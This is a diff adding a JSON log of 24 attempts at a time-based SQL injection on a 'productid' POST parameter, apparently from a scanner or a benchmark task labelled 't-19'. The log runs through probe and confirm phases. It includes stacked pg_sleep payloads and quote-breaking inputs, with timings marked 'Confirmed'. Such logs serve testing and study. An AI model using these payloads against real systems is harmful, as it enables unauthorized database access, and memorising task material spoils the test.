@@ -1,0 +1,30 @@
+{
+  "task": "t-19",
+  "count": 24,
+  "attempts": [
+    {"seq": 1, "phase": "RECON", "param": "productid", "payload": "(baseline)", "method": "POST", "status": 200, "elapsedMs": 456, "length": 9, "verdict": "Baseline"},
+    {"seq": 2, "phase": "PROBE", "param": "productid", "payload": "'; SELECT pg_sleep(4)-- -", "method": "POST", "status": 200, "elapsedMs": 237, "length": 7, "verdict": "None"},
+    {"seq": 3, "phase": "PROBE", "param": "productid", "payload": "'; SELECT pg_sleep(0)-- -", "method": "POST", "status": 200, "elapsedMs": 234, "length": 7, "verdict": "None"},
+    {"seq": 4, "phase": "PROBE", "param": "productid", "payload": "1; SELECT pg_sleep(4)-- -", "method": "POST", "status": 200, "elapsedMs": 4416, "length": 7, "verdict": "None"},
+    {"seq": 5, "phase": "PROBE", "param": "productid", "payload": "1; SELECT pg_sleep(0)-- -", "method": "POST", "status": 400, "elapsedMs": 212, "length": 19, "verdict": "None"},
+    {"seq": 6, "phase": "PROBE", "param": "productid", "payload": "'", "method": "POST", "status": 400, "elapsedMs": 208, "length": 41, "verdict": "None"},
+    {"seq": 7, "phase": "PROBE", "param": "productid", "payload": "\"", "method": "POST", "status": 200, "elapsedMs": 414, "length": 7, "verdict": "None"},
+    {"seq": 8, "phase": "PROBE", "param": "productid", "payload": "')", "method": "POST", "status": 200, "elapsedMs": 411, "length": 7, "verdict": "None"},
+    {"seq": 9, "phase": "PROBE", "param": "productid", "payload": "'))", "method": "POST", "status": 200, "elapsedMs": 415, "length": 7, "verdict": "None"},
+    {"seq": 10, "phase": "CONFIRM", "param": "productid", "payload": "1; SELECT pg_sleep(4)-- -", "method": "POST", "status": 200, "elapsedMs": 4455, "length": 7, "verdict": "Confirmed"},
+    {"seq": 11, "phase": "CONFIRM", "param": "productid", "payload": "1; SELECT pg_sleep(0)-- -", "method": "POST", "status": 200, "elapsedMs": 414, "length": 7, "verdict": "Control"},
+    {"seq": 12, "phase": "CONFIRM", "param": "productid", "payload": "(baseline)", "method": "POST", "status": 200, "elapsedMs": 453, "length": 9, "verdict": "Baseline"},
+    {"seq": 13, "phase": "CONFIRM", "param": "productid", "payload": "1; SELECT pg_sleep(4)-- -", "method": "POST", "status": 200, "elapsedMs": 4457, "length": 7, "verdict": "Confirmed"},
+    {"seq": 14, "phase": "CONFIRM", "param": "productid", "payload": "1; SELECT pg_sleep(0)-- -", "method": "POST", "status": 200, "elapsedMs": 409, "length": 7, "verdict": "Control"},
+    {"seq": 15, "phase": "CONFIRM", "param": "productid", "payload": "(baseline)", "method": "POST", "status": 200, "elapsedMs": 450, "length": 9, "verdict": "Baseline"},
+    {"seq": 16, "phase": "CONFIRM", "param": "productid", "payload": "1; SELECT pg_sleep(4)-- -", "method": "POST", "status": 200, "elapsedMs": 4452, "length": 7, "verdict": "Confirmed"},
+    {"seq": 17, "phase": "CONFIRM", "param": "productid", "payload": "1; SELECT pg_sleep(0)-- -", "method": "POST", "status": 200, "elapsedMs": 409, "length": 7, "verdict": "Control"},
+    {"seq": 18, "phase": "CONFIRM", "param": "productid", "payload": "(baseline)", "method": "POST", "status": 200, "elapsedMs": 448, "length": 9, "verdict": "Baseline"},
+    {"seq": 19, "phase": "CONFIRM", "param": "productid", "payload": "1; SELECT pg_sleep(4)-- -", "method": "POST", "status": 200, "elapsedMs": 4454, "length": 7, "verdict": "Confirmed"},
+    {"seq": 20, "phase": "CONFIRM", "param": "productid", "payload": "1; SELECT pg_sleep(0)-- -", "method": "POST", "status": 200, "elapsedMs": 410, "length": 7, "verdict": "Control"},
+    {"seq": 21, "phase": "CONFIRM", "param": "productid", "payload": "(baseline)", "method": "POST", "status": 200, "elapsedMs": 451, "length": 9, "verdict": "Baseline"},
+    {"seq": 22, "phase": "CONFIRM", "param": "productid", "payload": "1; SELECT pg_sleep(4)-- -", "method": "POST", "status": 200, "elapsedMs": 4456, "length": 7, "verdict": "Confirmed"},
+    {"seq": 23, "phase": "CONFIRM", "param": "productid", "payload": "1; SELECT pg_sleep(0)-- -", "method": "POST", "status": 200, "elapsedMs": 409, "length": 7, "verdict": "Control"},
+    {"seq": 24, "phase": "CONFIRM", "param": "productid", "payload": "(baseline)", "method": "POST", "status": 200, "elapsedMs": 451, "length": 9, "verdict": "Baseline"}
+  ]
+}
